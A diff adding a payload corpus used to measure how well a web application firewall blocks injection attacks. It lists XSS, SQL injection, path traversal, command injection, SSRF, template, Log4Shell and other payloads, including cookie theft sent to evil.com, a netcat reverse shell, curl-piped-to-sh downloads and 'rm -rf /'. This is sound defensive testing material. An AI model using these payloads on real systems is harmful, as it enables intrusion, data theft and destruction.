@@ -1,0 +1,94 @@
+# wafcurs adversarial corpus — one payload per line, '#' lines ignored.
+# Each payload is injected by bench-vs-crs into every trained injection point
+# (q/order query, /login form, /api/items JSON, /users/{id} path). Categories
+# span the OWASP Top 10 injection classes plus common evasions, so the
+# block-rate reflects breadth, not a handful of canonical strings.
+
+# --- XSS ---
+<script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<svg/onload=alert(1)>
+"><svg onload=alert(1)>
+javascript:alert(document.cookie)
+<iframe src="javascript:alert(1)"></iframe>
+<body onload=alert(1)>
+<a href="javascript:alert(1)">x</a>
+<details open ontoggle=alert(1)>
+<script>fetch('//evil.com/'+document.cookie)</script>
+%3Cscript%3Ealert(1)%3C/script%3E
+<ScRiPt>alert(1)</ScRiPt>
+<img src=x onerror=&#97;lert(1)>
+<svg><animate onbegin=alert(1) attributeName=x>
+
+# --- SQL injection ---
+' OR '1'='1
+' OR 1=1--
+1'; DROP TABLE users--
+' UNION SELECT NULL,NULL,NULL--
+admin'--
+1' AND SLEEP(5)--
+' OR 'a'='a
+") OR ("1"="1
+'; EXEC xp_cmdshell('whoami')--
+UNION/**/SELECT/**/password/**/FROM/**/users
+1 OR 1=1#
+' OR 1=1 LIMIT 1 -- -
+0x27206f7220273127 3d2731
+') UNION SELECT @@version-- -
+1';WAITFOR DELAY '0:0:5'--
+
+# --- Path traversal / LFI ---
+../../etc/passwd
+../../../../etc/passwd
+..\..\windows\system32\config\sam
+%2e%2e%2fetc%2fpasswd
+....//....//etc/passwd
+..%252f..%252fetc%252fpasswd
+/var/www/../../etc/shadow
+php://filter/convert.base64-encode/resource=index.php
+..%c0%af..%c0%afetc/passwd
+file:///etc/passwd
+
+# --- Command injection ---
+; cat /etc/passwd
+| nc attacker.com 4444 -e /bin/sh
+$(whoami)
+`id`
+& ping -c 1 attacker.com
+; rm -rf /
+|| curl http://evil.com/x | sh
+%0acat%20/etc/passwd
+$(curl${IFS}evil.com)
+;sleep 10;
+> /dev/tcp/attacker/4444
+
+# --- SSRF ---
+http://169.254.169.254/latest/meta-data/
+http://localhost:6379/
+gopher://127.0.0.1:6379/_FLUSHALL
+http://[::1]:80/
+http://0177.0.0.1/
+dict://127.0.0.1:11211/stats
+
+# --- Template / expression injection ---
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+#{7*7}
+{{config.items()}}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+*{7*7}
+{{''.__class__.__mro__[1].__subclasses__()}}
+
+# --- Log4Shell / JNDI ---
+${jndi:ldap://attacker.com/x}
+${${::-j}ndi:ldap://x.y/z}
+${jndi:rmi://attacker.com/a}
+${jndi:dns://attacker.com/b}
+
+# --- NoSQL / LDAP / header / misc ---
+{"$gt":""}
+admin)(|(password=*)
+*)(uid=*))(|(uid=*
+%0d%0aSet-Cookie:%20sessid=evil
+\r\nLocation: http://evil.com
